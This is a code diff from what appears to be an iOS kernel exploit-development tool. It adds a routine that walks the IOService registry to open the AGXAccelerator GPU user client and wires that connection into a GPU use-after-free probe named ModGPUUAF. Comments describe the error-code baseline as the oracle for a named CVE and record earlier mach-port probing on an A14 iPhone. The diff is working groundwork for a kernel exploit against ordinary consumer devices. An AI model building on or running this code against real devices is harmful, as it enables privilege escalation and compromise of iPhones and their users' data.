@@ -3678,8 +3678,21 @@ NSString *ModGPUUAF(void) {
         return out;
     }
 
+    // The real GPU resource user client: AGXAccelerator* opened via the plane
+    // walk.  Its baseline is the documented one (every ID -> 0xe00002c2).
+    uint32_t agxType = 0;
+    io_connect_t agx = gpu_open_agx(&agxType);
+    if (agx) {
+        jpegUAFFlog([NSString stringWithFormat:
+                    @"[+] AGX user client conn=0x%x type=%u", agx, agxType]);
+        [out appendFormat:@"AGX user client conn=0x%x type=%u\n", agx, agxType];
+    } else {
+        [out appendString:@"AGX user client not openable\n"];
+    }
+
     for (NSDictionary *cd in cands) {
     io_connect_t conn = (io_connect_t)[cd[@"port"] unsignedIntValue];
+    if (agx) conn = agx;   // prefer the connection with the real baseline
     jpegUAFFlog([NSString stringWithFormat:@"[+] trying conn=0x%x", conn]);
     [out appendFormat:@"conn=0x%x: id1=%#x id2=%#x id5=%#x\n", conn,
         [cd[@"k1"] unsignedIntValue], [cd[@"k2"] unsignedIntValue],
@@ -3920,6 +3933,44 @@ NSString *ModAGXTrap(void) {
     [out appendFormat:@"AGX user clients opened: %d\n", opened];
     [out appendString:@"agx trap done\n"];
     return out;
+}
+
+// ---- open the REAL GPU resource user client -------------------------------
+// The AGX trap probe found it.  Two things were wrong before:
+//   1. the service is AGXAcceleratorG13P_B0 on this A14 device - G15P is the
+//      A17 Pro name and belongs to the OTHER phone, so every earlier AGX probe
+//      on the 12 mini was driving a service that does not exist here;
+//   2. the mach-port scan finds one port whose trap2(sel=3,id=1) is not
+//      0xe00002c2, but that port answers kr=0 for every id, so it is a no-op.
+// The user client we open ourselves gives exactly the documented baseline:
+//      sel=3 id 1..32 -> 0xe00002c2 : 32
+// which is the oracle CVE-2026-64788 is built on.  This opens it by walking the
+// IOService plane and matching the AGXAccelerator prefix, at every type.
+static io_connect_t gpu_open_agx(uint32_t *outType) {
+    io_iterator_t it = 0;
+    CFMutableDictionaryRef m = IOServiceMatching(kIOServicePlane);
+    if (IOServiceGetMatchingServices(kIOMainPortDefault, m, &it) != KERN_SUCCESS
+        || !it) return 0;
+    io_connect_t found = 0;
+    io_service_t svc;
+    while ((svc = IOIteratorNext(it)) != 0) {
+        io_name_t nm;
+        if (IORegistryEntryGetName(svc, nm) == KERN_SUCCESS &&
+            strncmp(nm, "AGXAccelerator", 13) == 0) {
+            for (uint32_t type = 0; type < 8 && !found; type++) {
+                io_connect_t c = 0;
+                if (IOServiceOpen(svc, mach_task_self(), type, &c) == KERN_SUCCESS
+                    && c) {
+                    found = c;
+                    if (outType) *outType = type;
+                }
+            }
+        }
+        IOObjectRelease(svc);
+        if (found) break;
+    }
+    IOObjectRelease(it);
+    return found;
 }
 
 NSString *ModIOTimeSyncReach(void) {
